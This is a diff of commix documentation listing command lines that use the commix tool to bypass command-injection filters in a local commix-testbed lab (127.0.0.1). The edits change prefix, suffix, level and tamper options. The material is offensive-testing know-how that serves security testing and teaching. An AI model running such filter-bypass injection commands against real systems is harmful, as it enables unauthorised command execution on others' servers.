@@ -2,11 +2,11 @@
 
 1. *Filter [lax_domain_name.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/lax_domain_name.php) bypass:*
 
-`python commix.py --url="http://127.0.0.1/scenarios/filters/lax_domain_name.php" --data="addr=127.0.0.1" --prefix="a.b.c" --suffix="d.e.f"`
+`python commix.py --url="http://127.0.0.1/scenarios/filters/lax_domain_name.php" --data="addr=127.0.0.1" --suffix="d.e.f"`
 
 2. *Filter [nested_quotes.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/nested_quotes.php) bypass:*
 
-`python commix.py --url="http://127.0.0.1/scenarios/filters/nested_quotes.php" --data="addr=127.0.0.1" --prefix="\"" --suffix="\""`
+`python commix.py --url="http://127.0.0.1/scenarios/filters/nested_quotes.php" --data="addr=127.0.0.1" --level=3`
 
 3. *Filter [no_space.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space.php) bypass:*
 
@@ -30,7 +30,7 @@
 
 8. *Filter [no_white_chars_start_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars_start_alphanum.php) bypass:*
 
-`python commix.py --url="http://127.0.0.1/scenarios/filters/no_white_chars_start_alphanum.php" --data="addr=127.0.0.1" --tamper="space2ifs" --prefix="abc"`
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_white_chars_start_alphanum.php" --data="addr=127.0.0.1" --tamper="space2ifs"`
 
 9. *Filter [no_white_chars_stop_alnum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars_stop_alnum.php) bypass:*
 
@@ -38,7 +38,7 @@
 
 10. *Filter [simple_stop_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/simple_stop_alphanum.php) bypass:*
 
-`python commix.py --url="http://127.0.0.1/scenarios/filters/simple_stop_alphanum.php" --data="addr=127.0.0.1" --prefix="abc"`
+`python commix.py --url="http://127.0.0.1/scenarios/filters/simple_stop_alphanum.php" --data="addr=127.0.0.1"`
 
 11. *Filter [simple_start_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/simple_start_alphanum.php) bypass:*
 
